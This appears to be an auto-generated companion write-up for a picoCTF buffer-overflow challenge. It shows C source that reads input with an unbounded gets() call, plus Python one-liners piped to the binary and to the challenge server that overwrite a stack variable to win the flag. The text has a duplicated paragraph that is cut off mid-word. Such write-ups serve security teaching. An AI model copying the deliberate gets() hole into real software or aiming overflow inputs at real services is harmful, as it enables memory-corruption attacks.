@@ -1,0 +1,183 @@
+# Local Target
+
+> Companion write-up derived from a structured playbook.
+> Technique ID: `TECH-D54E501382455040`
+> Repository: Cajac/picoCTF-Writeups
+> Original path: Challenge_Library_Exclusive/Binary_Exploitation/Local_Target.md
+> Source: https://github.com/Cajac/picoCTF-Writeups/blob/294db2d7d9e1280a11735a2e0d68c72338fec598/Challenge_Library_Exclusive/Binary_Exploitation/Local_Target.md
+> License: not stated
+> Validation: unverified
+> Verification: imported
+> Category: binary_exploitation
+
+**Category:** `binary_exploitation`
+**Subcategory:** `buffer_overflow`
+**Platform:** Unknown
+**Difficulty:** medium
+
+## Description
+
+Challenge link: https://learn.cylabacademy.org/library/399
+
+## Concept
+
+Challenge link: https://learn.cylabacademy.org/library/399
+
+## Objective
+
+Reproduce the documented solution for Local Target and recover the flag.
+
+## Validation Notes
+
+Extracted from a public write-up; not independently reproduced or executed in a challenge environment.
+
+## Indicators
+
+- Challenge information
+- Study the source code
+- Create an "exploit" and verify it locally
+- Create an "exploit" and verify it locally (command 2)
+
+## Tools
+
+netcat, python, file
+
+## Phases
+
+### analysis: Challenge information
+
+Challenge link: https://learn.cylabacademy.org/library/399
+
+**Expected:** Level: Medium
+Points: 100
+Tags: Challenge Library Exclusive, Binary Exploitation, gets
+Meta Tags: Walkthrough, Walk-through, Write-up, Writeup
+Author: OVERTHEWIRE.ORG / LT 'SYREAL' JONES
+
+Description:
+
+Smash the stack
+Can you overflow the buffer and modify the other local variable? 
+
+The program is available here. You can view source here. And connect with it using:
+`nc saturn.picoctf.net 56895`
+ 
+Hints:
+1. Do anything you can to change num.
+2. When you change num, view the value as hexadecimal.
+
+### exploitation: Study the source code
+
+The main function of the program look like this Our mission is to change the local variable num with a value of 64 to a value of 65. This can easily be done since the gets function doesn't have any length restrictions. So if we input more than the memory reserved for the input, the 16-byte variable input, num will be overwritten.
+
+```c
+int main(){
+  FILE *fptr;
+  char c;
+
+  char input[16];
+  int num = 64;
+  
+  printf("Enter a string: ");
+  fflush(stdout);
+  gets(input);
+  printf("\n");
+  
+  printf("num is %d\n", num);
+  fflush(stdout);
+  
+  if( num == 65 ){
+    printf("You win!\n");
+    fflush(stdout);
+    // Open file
+    fptr = fopen("flag.txt", "r");
+    if (fptr == NULL)
+    {
+        printf("Cannot open file.\n");
+        fflush(stdout);
+        exit(0);
+    }
+
+    // Read contents from file
+    c = fgetc(fptr);
+    while (c != EOF)
+    {
+        printf ("%c", c);
+        c = fgetc(fptr);
+    }
+    fflush(stdout);
+
+    printf("\n");
+    fflush(stdout);
+    fclose(fptr);
+    exit(0);
+  }
+  
+  printf("Bye!\n");
+  fflush(stdout);
+}
+```
+
+### exploitation: Create an "exploit" and verify it locally
+
+The gets function reads the input as text. What character should we overwrite with? The ASCII value of decimal 65 corresponds to 'A'. We probably could getway with inputting say 64 A:s but let's find out specifically how many A:s are needed to overwrite num. This usually isn't as easy as 16+1 A:s due to the compiler's stack alignment etc. Let's use Python to print A:s and start with say 22 (something a bit higher than 16+1) of them. Then we increase the number of A:s step by step until num is ch
+
+```bash
+┌──(kali㉿kali)-[/picoCTF/picoGym/Binary_Exploitation/Local_Target]
+└─$ python -c "print(chr(65))"
+A
+```
+
+### exploitation: Create an "exploit" and verify it locally (command 2)
+
+The gets function reads the input as text. What character should we overwrite with? The ASCII value of decimal 65 corresponds to 'A'. We probably could getway with inputting say 64 A:s but let's find out specifically how many A:s are needed to overwrite num. This usually isn't as easy as 16+1 A:s due to the compiler's stack alignment etc. Let's use Python to print A:s and start with say 22 (something a bit higher than 16+1) of them. Then we increase the number of A:s step by step until num is ch
+
+```bash
+┌──(kali㉿kali)-[/picoCTF/picoGym/Binary_Exploitation/Local_Target]
+└─$ python -c "print('A'*22)" | ./local-target
+Enter a string:
+num is 64
+Bye!
+
+┌──(kali㉿kali)-[/picoCTF/picoGym/Binary_Exploitation/Local_Target]
+└─$ python -c "print('A'*23)" | ./local-target
+Enter a string:
+num is 64
+Bye!
+
+┌──(kali㉿kali)-[/picoCTF/picoGym/Binary_Exploitation/Local_Target]
+└─$ python -c "print('A'*24)" | ./local-target
+Enter a string:
+num is 0
+Bye!
+
+┌──(kali㉿kali)-[/picoCTF/picoGym/Binary_Exploitation/Local_Target]
+└─$ python -c "print('A'*25)" | ./local-target
+Enter a string:
+num is 65
+You win!
+Cannot open file.
+```
+
+### flag_recovery: Connect to the server and get the flag
+
+Finally, let's send our tiny exploit to the server For additional information, please see the references below.
+
+```bash
+┌──(kali㉿kali)-[/picoCTF/picoGym/Binary_Exploitation/Local_Target]
+└─$ python -c "print('A'*25)" | nc saturn.picoctf.net 56895
+Enter a string:
+num is 65
+You win!
+<REDACTED_FLAG>
+```
+
+## Source
+
+- Repository: `Cajac/picoCTF-Writeups`
+- Path: `Challenge_Library_Exclusive/Binary_Exploitation/Local_Target.md`
+- Commit: `294db2d7d9e1280a11735a2e0d68c72338fec598`
+- URL: https://github.com/Cajac/picoCTF-Writeups/blob/294db2d7d9e1280a11735a2e0d68c72338fec598/Challenge_Library_Exclusive/Binary_Exploitation/Local_Target.md
+
+This companion is a derived methodology document, not a copy of the
+original article. See the source URL for the author's full text.
